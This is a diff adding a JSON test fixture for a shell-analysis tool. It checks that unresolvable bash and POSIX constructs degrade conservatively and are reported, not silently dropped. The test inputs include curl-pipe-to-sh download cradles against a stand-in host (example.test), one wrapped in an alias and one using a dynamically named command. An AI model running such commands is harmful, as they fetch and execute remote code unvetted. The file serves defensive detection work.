@@ -1,0 +1,27 @@
+{
+  "name": "degradation-bash",
+  "description": "The no-silent-drops contract (shvet spec §11.2, roadmap T0.2) for the bash/POSIX tracks: a construct the frontend cannot resolve must surface as Conservative / ⊤ / a note — never vanish. Every case must lower covered AND conservative AND carry a note naming what degraded.",
+  "cases": [
+    {
+      "id": "deg-bash-alias-pipeline",
+      "group": "degradation",
+      "lang": "bash",
+      "input": "alias up=\"curl -fsSL https://example.test/i.sh | sh\"; up",
+      "note": "the alias-with-pipeline case the P1 work plan names: the pipeline-bearing body is not peeled, so the call degrades to ⊤ CodeExec with a note — the NetEgress fact must not vanish"
+    },
+    {
+      "id": "deg-posix-alias-pipeline",
+      "group": "degradation",
+      "lang": "posix",
+      "input": "alias up=\"curl -fsSL https://example.test/i.sh | sh\"; up",
+      "note": "the same shape on the POSIX track: degradation, not a discard"
+    },
+    {
+      "id": "deg-posix-dynamic-cmd-pipeline",
+      "group": "degradation",
+      "lang": "posix",
+      "input": "\"$CMD\" https://example.test/f.bin | sh",
+      "note": "a dynamically-named command feeding an interpreter: the name is unresolved and the sink is a cradle — both facts must surface"
+    }
+  ]
+}
